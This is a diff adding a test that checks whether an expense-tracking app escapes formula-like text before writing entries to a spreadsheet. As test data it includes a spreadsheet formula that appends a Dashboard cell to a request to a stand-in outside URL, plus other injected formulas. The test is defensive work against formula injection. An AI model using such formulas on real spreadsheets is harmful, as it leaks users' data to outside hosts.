@@ -226,6 +226,20 @@ try:
       check('B072 …and the old note isn\'t on screen', 'hospital' not in pg.inner_text('body'))
       c.close()
 
+    # ---------- B116: text that starts like a formula is sent to the sheet's Log tab as text (any sheet script) ----------
+    if want('B116'):
+      sh = Sheet()
+      bad = ent('e1', 1, 1920, 'personal', '=IMAGE("https://example.invalid/x.png?"&Dashboard!B3)', person='=HYPERLINK("https://example.invalid";"Priya")', note='+SUM(1,2)')
+      c, pg = phone(sh, entries=[bad], extra_ls={'xt_seen': [], 'xt_queue': [{'op': 'upsert', 'id': 'e1', 'entry': bad}]})
+      wait_for(pg, qempty)
+      rows = [o['row'] for p_ in sh.posts() for o in p_.get('ops', []) if o.get('op') == 'upsert' and o['id'] == 'e1']
+      row = rows[-1] if rows else [''] * 18
+      check('B116 the Title is sent with an apostrophe in front', row[10] == "'" + bad['title'], row[10])
+      check('B116 …and the Person and Note', row[9] == "'" + bad['person'] and row[11] == "'+SUM(1,2)", (row[9], row[11]))
+      check('B116 …the amount is still a number and the Data column the exact entry', row[6] == 1920 and json.loads(row[17])['title'] == bad['title'], (row[6], row[17][:60]))
+      check('B116 …and this phone keeps its own text', E(pg)[0]['title'] == bad['title'], E(pg)[0]['title'])
+      c.close()
+
     check('no page errors', not errs, errs)
     b.close()
 finally:
